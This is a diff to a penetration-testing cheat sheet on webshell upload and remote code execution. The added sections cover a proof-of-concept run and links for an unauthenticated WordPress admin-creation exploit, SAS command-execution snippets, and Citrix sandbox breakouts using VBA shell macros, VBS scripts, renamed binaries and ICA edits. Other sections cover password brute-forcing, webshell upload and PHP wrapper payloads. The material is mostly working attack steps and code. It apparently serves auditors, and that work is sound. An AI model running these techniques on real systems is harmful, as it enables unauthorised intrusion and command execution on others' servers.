@@ -29,11 +29,12 @@
 - [Technique 1 - RCE using an IBM Domino Web administration console](#Technique-1-RCE-using-an-IBM-Domino-Web-administration-console)
 - [Technique 2 - RCE using a Jenkins web-based groovy script console](#Technique-2-RCE-using-a-Jenkins-web-based-groovy-script-console)
 - [Technique 3 - RCE using a Liferay CMS web-based groovy script console](#Technique-3-RCE-using-a-Liferay-CMS-web-based-groovy-script-console)
-- [Technique 4 - RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications](#Technique-4-RCE-by-exploiting-ASPNET-ViewState-deserialization-in-NET-Web-applications)
-- [Technique 5 - RCE by exploiting PHP wrappers in PHP Web applications](#Technique-5-RCE-by-exploiting-PHP-wrappers-in-PHP-Web-applications)
-- [Technique 6 - RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)](#Technique-6-RCE-by-exploiting-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
-- [Technique 7 - RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface](#Technique-7-RCE-by-exploiting-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
-- Technique 8 - ...
+- [Technique 4 - RCE using native functionalities in SAS software](#Technique-4-RCE-using-native-functionalities-in-SAS-software)
+- [Technique 5 - RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications](#Technique-5-RCE-by-exploiting-ASPNET-ViewState-deserialization-in-NET-Web-applications)
+- [Technique - - RCE by exploiting PHP wrappers in PHP Web applications](#Technique-6-RCE-by-exploiting-PHP-wrappers-in-PHP-Web-applications)
+- [Technique 7 - RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)](#Technique-7-RCE-by-exploiting-insecure-Java-Remote-Method-Invocation-APIs-Java-RMI)
+- [Technique 8 - RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface](#Technique-8-RCE-by-exploiting-an-open-Java-Debug-Wire-Protocol-JDWP-interface)
+- [Technique 9 - RCE by exploiting insufficient hardening on Citrix Virtual Apps (CVA portal)](#Technique-9-RCE-by-exploiting-insufficient-hardening-on-Citrix-Virtual-Apps-CVA-portal)
 
 #### III. List of common paths for the DocumentRoot directory (Web root directory) [LINK](#III-List-of-common-paths-for-the-DocumentRoot-directory-Web-root-directory)
 #### IV. Usefull Github links for Webshells [LINK](#IV-Usefull-Github-links-for-Webshells)
@@ -45,7 +46,7 @@
 #### Technique 1. Webshell upload using a PHPMYADMIN Web console
 ```
 ➤ Step 1. Log into the PHPMyAdmin Web console by exploiting the presence of default or easy guessable credentials,
-	   anonymous access or by performing a brute-force or dictionnary password attack using Burp proxy
+	    anonymous access or by performing a brute-force or dictionnary password attack using Burp proxy
            - URL: http://x.x.x.x/phpmyadmin or http://x.x.x.x/website-name/phpmyadmin)
            - Default or weak credentials: root:root, root and empty password
 	  
@@ -256,14 +257,16 @@ Other manual Webshell upload technique: https://securitysynapse.blogspot.com/201
 ```
 #### Technique 7. Webshell upload using a WORDPRESS CMS Website admin console
 ##### <i/>If you have admin privileges over a CMS such as WordPress, Kentico, DotNetNuke, Drupal, Joomla [...] then you can upload a webshell and execute OS commands.</i>
-``` 
+```
+Example 1 - Insecure configuration
+
 ➤ Step 1. Enumerate WordPress users or Guess the Wordpress admin's login  
            - root@kali:~/# wpscan --url http://x.x.x.x.x --enumerate p,u,t,tt)
   
-➤ Step 2. Perform a bruteforce or dictionnary password attack 
+➤ Step 2. Perform a bruteforce or dictionnary password attack and find a WP admin account protected by a weak password
            - root@kali:~/# wpscan --url http://x.x.x.x.x --wp-content-dir /wp-login.php --wordlist /root/Desktop/<path>/wordlist.dic --username admin
   
-➤ Step 3. Log into the WorPress admin console 
+➤ Step 3. Log into the WorPress admin console using the compromised account
            URL examples:
            - http://x.x.x.x/wp-login.php
            - http://x.x.x.x/wp-admin
@@ -281,6 +284,45 @@ Other manual Webshell upload technique: https://securitysynapse.blogspot.com/201
 	               + Finally browse the webshell and execute OS commands
 	                 > Https://website/wordpress-blog/wp-content/uploads/webshell.php?cmd=whoami
 ```
+```
+Example 2 - wp2shell (CVE-2026-63030 / CVE-2026-60137) - WordPress Pre-Auth RCE via REST API Batch Route Confusion and SQL Injection
+
+Multiple PoC scripts exist on GitHub to check and exploit the wp2shell vulnerability such as:
+- https://github.com/sergiointel/wp2shell-poc/tree/main
+- https://github.com/Icex0/wp2shell-poc
+
+➤ Step 1. Check if your target Wordpress website is prone to the wp2shell vulnerability
+		   jeff@kali:~/$ python3 poc.py https://target-wordpress-website.com --check
+		   [*] Target: https://target-wordpress-website.com
+		   [*] Calibrating the time-based SQL injection oracle
+		   [+] Target is vulnerable (baseline: 0.019s, delayed: 0.429s, SQL delay: 0.4s)
+		   [*] Check-only mode selected; no administrator account was created
+
+➤ Step 2. Exploit the wp2shell vulnerability to create an admin account as an unauthenticated attacker
+		   jeff@kali:~/$ python3 poc.py https://target-wordpress-website.com
+		   [*] Target: https://target-wordpress-website.com
+		   [*] Calibrating the time-based SQL injection oracle
+		   [+] Target is vulnerable (baseline: 0.019s, delayed: 0.429s, SQL delay: 0.4s)
+		   [*] Seeding three database-backed oEmbed cache posts
+		   [*] Extracting the WordPress table prefix and an administrator user ID
+		   [+] Posts table: wp_posts
+		   [+] Existing administrator ID: 1
+		   [*] Recovering the oEmbed cache post IDs
+		   [+] oEmbed cache post IDs: 5, 6, 7
+		   [*] Publishing the forged changeset and creating the administrator
+		   [*] Verifying the new account through blind SQL injection
+		   [+] Administrator account created and verified
+		       Username: w2s_<snip>
+		       Password: W2s!<snip>
+		       Email:    w2s_<snip>@wp2shell.local
+
+➤ Step 3. Log into the WordPress admin portal with your newly created admin account and upload a webshell using the WP plugin upload page
+		   + Go to 'https://target-wordpress-website.com/wordpress-blog/wp-admin/plugin-install.php?tab=upload'
+		   + Then upload your PHP webshell (and not a zip file) 
+		   + Finally browse your webshell and execute OS commands
+		     > https://target-wordpress-website.com/wordpress-blog/wp-content/uploads/webshell.php?cmd=whoami
+```
+
 
 #### Technique 8. Webshell upload using a DRUPAL CMS Website admin console
 ``` 
@@ -635,7 +677,24 @@ Note: Several PHP functions can be used in a webshell to execute OS commands suc
 		println "out> $sout err> $serr"
 ```
 
-#### Technique 4. RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications
+#### Technique 4. RCE using native functionalities in SAS software
+<i/>SAS software provides several native language features that can execute operating-system commands from a SAS session, including notably the X statement, the %SYSEXEC macro statement and the CALL SYSTEM routine.
+Note that SAS server security policies must permit the relevant functionality. OS command execution can be disabled. </i>
+```    
+➤ Step 1. Log into the SAS studio web interface (development application for SAS)
+➤ Step 2. Create a new SAS program
+➤ Step 3. Use native SAS features in your SAS code to execute OS commands  
+	   	   + Example 1: Executing a UNIX command using the 'X Statement' (X command ; )
+	            > SAS code: "x ls -l;" 
+	   	   + Example 2: Executing a UNIX command using the 'CALL SYSTEM' routine from a DATA step
+	     	    > SAS code: "data _null_; call system ('id > /tmp/audit.txt'); run;"
+	   	   + Example 3: Executing several UNIX commands using the '%SYSEXEC macro'
+	    	    > SAS code: "%macro pwdls;   %sysexec %str(pwd;ls -l);   %mend pwdls;   %pwdls;"
+➤ Step 4. Run your SAS program to execute the OS commands on the remote SAS underlying server
+```
+
+
+#### Technique 5. RCE by exploiting ASP.NET ViewState deserialization in .NET Web applications
 <i/>Note: It is generally possible to run code on a web server where a valid ViewState can be forged. This can be done if the MAC validation feature has been disabled or by knowing the validation and/or decryption keys and its algorithm used by the .NET Framework.</i>
 <i/>Usefull links: https://notsosecure.com/exploiting-viewstate-deserialization-using-blacklist3r-and-ysoserial-net and https://soroush.me/blog/2019/04/exploiting-deserialisation-in-asp-net-via-viewstate/</i>
 ```
@@ -694,7 +753,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 
 ➤ Step 5. Send an HTTP POST request with the generated "_ViewState=<signed-encrypted-payload-generated-with-yoserial>" to a Web page of the target Website to execute arbitrary OS command on the underlying Windows server
 ```
-#### Technique 5. RCE by exploiting PHP wrappers in PHP Web applications
+#### Technique 6. RCE by exploiting PHP wrappers in PHP Web applications
 ```
 ➤ Example 1 - Wrapper 'data://'
   -----------------------------
@@ -718,7 +777,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
            - curl --user-agent "AUDIT" "https://example.com/index.php?page=expect://whoami"
            - curl --user-agent "AUDIT" "https://example.com/?parameter=expect://whoami"
 ```
-#### Technique 6. RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)
+#### Technique 7. RCE by exploiting insecure Java Remote Method Invocation APIs (Java RMI)
 <i/>Note: Insecure configuration of the Java RMI APIs used by multiple Java products could lead to unauthenticated remote code execution (RCE). Usefull links: https://book.hacktricks.xyz/network-services-pentesting/1099-pentesting-java-rmi and https://swisskyrepo.github.io/PayloadsAllTheThings/Java%20RMI/</i>
 ```
 ➤ Step 1. Identify JAVA RMI APIs that are exposed on the Internet or on the internal network of the company that you are auditing.
@@ -893,7 +952,7 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     # configure also the payload if needed
 	     run
 ```
-#### Technique 7. RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface
+#### Technique 8. RCE by exploiting an open Java Debug Wire Protocol (JDWP) interface
 <i/>Note: The Java Debug Wire Protocol lacks of authentication and encryption mechanisms.</i>
 ```
 ➤ Step 1. Use the NMAP port scanner to discover a Java Debug Wire Protocol (JDWP) interface exposed on your target network.
@@ -931,6 +990,121 @@ Example 3 - Context: .Net framework > 4,5 and EnableViewStateMac=true and ViewSt
 	     |   Sat Aug 19 12:21:11 Central European Daylight Time 2016
 	     |_
 
+```
+#### Technique 9. RCE by exploiting insufficient hardening on Citrix Virtual Apps (CVA portal)
+
+<i/>There are multiple ways to bypass Citrix restrictions and execute OS commands if a Citrix Virtual Apps portal is not properly hardened.
+Very often Citrix portals publish at least Web browser(s) software and MS Office software.</i>
+
+```
+Example 1 - You have access to Office software (e.g., excel) on the Citrix portal 
+
+➤ Step 1. In Excel,on the File tab, go to Options > Customize Ribbon.
+➤ Step 2. Under "Customize the Ribbon" and under Main Tabs, select the Developer check box, and then press OK.
+➤ Step 3. Go to the Developper tab and create a new macro and insert the following VBA code:
+
+   	      + Example 1 - Starting PowerShell
+			Sub test()
+				Dim RETVAL
+				RETVAL = Shell("C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", 1)
+			End Sub
+
+   	      + Example 2 - Executing OS commands using "cmd /K"
+			Sub mycmd()
+				Dim Result As String
+				Dim Name As String
+				Dim mycmd As String
+				mycmd = "cmd.exe /k hostname"
+				'mycmd = Sheet1.Cells(1, 1)
+				'Name = "Shell command result"
+				'Sheets.Add , Sheets(Sheets.Count)
+				'Sheets(Sheets.Count).Name = Name
+				Shell (mycmd)
+				'Sheets(Sheets.Count).Cells(16, 2) = Result
+				MsgBox "Command successfully executed."
+			End Sub
+
+   	      + Example 3 - Gaining an "file explorer"
+			Sub BrowseFolder  
+				Set oXL=CreateObject("Excel.Application")  
+				File_Name=oXL.GetOpenFilename("All Files (*.*),*.*",,"Select file",False)  
+				If File_Name = "False" then  
+				Msgbox "Try Again"  
+				Set oXL=nothing  
+				Exit sub  
+				End If  
+				ActiveDocument.Variables("vFileName").SetContent File_Name, True  
+			End Sub
+➤ Step 4. Save and run the macro to excute your commands. 
+```
+```
+Example 2 - You have access to a Web browser on the Citrix portal (msedge, firefox, chrome) 
+
+➤ Step 1. Use one of the multiple Web browser functions to start a Windows file explorer such as for examples:
+		  A - "Properties" > "Security" > "Certificates" > "Add or Import" > "Browse" button => Done !
+		  B - "File" or "Save as" buttons => Done !
+		  C - Use the "Help", "Open", "Search" and "Print" features
+➤ Step 2. Then browse the Windows file system, and:
+          + Option 1 
+		    Select and double click on "cdm.exe" or "powershell.exe". If you are blocked  try to copy the binary "cdm.exe" 
+			or "powershell.exe" and to rename it to "msedge", "notepad" or "explorer.exe" to bypass basic restrictions based
+			on binary name and to be able to run it.
+
+          + Option 2
+ 			Create a batch file (e.g., cmd.bat) with:
+			- cmd.exe
+				or
+			- echo off
+			  command
+			  echo on
+
+          + Option 3 
+			Create a Host Scripting File (cmd.vbs) with:
+				Option Explicit
+				Dim objShell
+				Set objShell = CreateObject("WScript.Shell")
+				objShell.Run "%comspec% /k"
+				WScript.Quit 	
+➤ Step 3. Obtain a command prompt (cmd or powershell)		
+```
+```
+Example 3 - You have access to the following software on the Citrix portal: SQLDevelopper, WinSCP, Putty, or SAPGui.
+		    + Use the "Help" or "About" page to pop-up the default browser (for example by clicking on an URL/HyperLink)
+		    + Use the "Print" or "Save" or "Import" or "Export" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
+		    + Play with the plugins and add-ons 
+```
+```
+Example 4 - You have access to tAdobe PDF file reader on the Citrix portal
+			> Use the "Save as" or "Print" function to pop-up a Windows file explorer and then create and open an excel file or a .bat file
+			> Use the "Browser" function to browse local and network share folders and then escape from the CITRIX restricted environment/sandbox
+```
+```
+Example 5 - Alter the default .ICA file (e.g., Application-cible.ICA)
+			+ Examples:
+			  > InitialProgram=cmd.exe
+			  > InitialProgram=c:\windows\system32\cmd.exe
+			  > InitialProgram=explorer.exe
+```
+```
+Example 6 - Use keyboard shortcuts and hotkeys to break-out from the Citrix restricted environement
+		  > Ctrl + h				View History
+		  > Ctrl + n				New Browser
+		  > Shift + Left Click		New Browser 
+		  > Ctrl + o				Internet Address (browse feature)
+		  > Ctrl + p				Print (to file) 
+		  > Right Click (Shift + F10) 
+			- Save Image As
+			- View Source
+		  > F1						Jump to URL
+		  > SHIFT + F2				Toggle Title Bar 
+		  > SHIFT + F1				Local Task List
+		  > SHIFT + F3				Close Remote Application
+		  > CTRL + F1				Displays Windows Security Desktop – Ctrl+Alt+Del
+		  > CTRL + F2				Remote Task List
+		  > CTRL + F3				Remote Task Manager (Ctrl+Shift+ESC)
+		  > ALT + F2				Cycle through programs 
+		  > ALT+PLUS				Alt+TAB
+		  > ALT+MINUS				ALT+SHIFT+TAB
 ```
 -----------------
 
